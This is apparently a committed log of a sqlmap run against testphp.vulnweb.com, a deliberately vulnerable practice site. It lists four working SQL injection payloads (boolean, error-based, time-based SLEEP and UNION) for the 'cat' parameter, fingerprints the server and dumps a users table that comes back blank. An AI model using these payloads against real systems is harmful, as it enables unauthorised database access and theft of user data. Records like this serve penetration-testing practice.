@@ -1,0 +1,70 @@
+        ___
+       __H__
+ ___ ___[.]_____ ___ ___  {1.9.10.5#dev}
+|_ -| . ["]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 13:02:21 /2025-11-02/
+
+[13:02:22] [INFO] resuming back-end DBMS 'mysql' 
+[13:02:22] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: cat (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: cat=1 AND 8445=8445
+
+    Type: error-based
+    Title: MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)
+    Payload: cat=1 AND GTID_SUBSET(CONCAT(0x7171717a71,(SELECT (ELT(8327=8327,1))),0x71706a7a71),8327)
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: cat=1 AND (SELECT 8069 FROM (SELECT(SLEEP(5)))VXMk)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 11 columns
+    Payload: cat=1 UNION ALL SELECT NULL,CONCAT(0x7171717a71,0x4a48746a7978557961554e5444775373764f6257717445417851634f476c526550546776674e6763,0x71706a7a71),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- -
+---
+[13:02:24] [INFO] the back-end DBMS is MySQL
+web server operating system: Linux Ubuntu
+web application technology: PHP 5.6.40, Nginx 1.19.0
+back-end DBMS: MySQL >= 5.6
+[13:02:24] [INFO] fetching entries of column(s) '`name`,email,id' for table 'users' in database 'acuart'
+[13:02:26] [WARNING] something went wrong with full UNION technique (could be because of limitation on retrieved number of entries). Falling back to partial UNION technique
+[13:02:29] [INFO] fetching number of column(s) '`name`,email,id' entries for table 'users' in database 'acuart'
+[13:02:29] [INFO] resumed: 1
+[13:02:29] [WARNING] running in a single-thread mode. Please consider usage of option '--threads' for faster data retrieval
+
+[13:02:29] [INFO] retrieved: 
+
+[13:02:31] [INFO] retrieved: [13:02:31] [WARNING] (case) time-based comparison requires reset of statistical model, please wait.............................. (done)
+[13:02:47] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions 
+
+[13:02:50] [WARNING] in case of continuous data retrieval problems you are advised to try a switch '--no-cast' or switch '--hex'
+
+[13:02:50] [INFO] retrieved: 
+
+[13:02:52] [INFO] retrieved: 
+
+[13:02:54] [INFO] retrieved: 
+
+[13:02:56] [INFO] retrieved: 
+Database: acuart
+Table: users
+[1 entry]
++---------+---------+---------+
+| id      | name    | email   |
++---------+---------+---------+
+| <blank> | <blank> | <blank> |
++---------+---------+---------+
+
+[13:02:58] [INFO] table 'acuart.users' dumped to CSV file 'C:\Users\Phoenix\AppData\Local\sqlmap\output\testphp.vulnweb.com\dump\acuart\users.csv'
+[13:02:58] [INFO] fetched data logged to text files under 'C:\Users\Phoenix\AppData\Local\sqlmap\output\testphp.vulnweb.com'
+
+[*] ending @ 13:02:58 /2025-11-02/
+
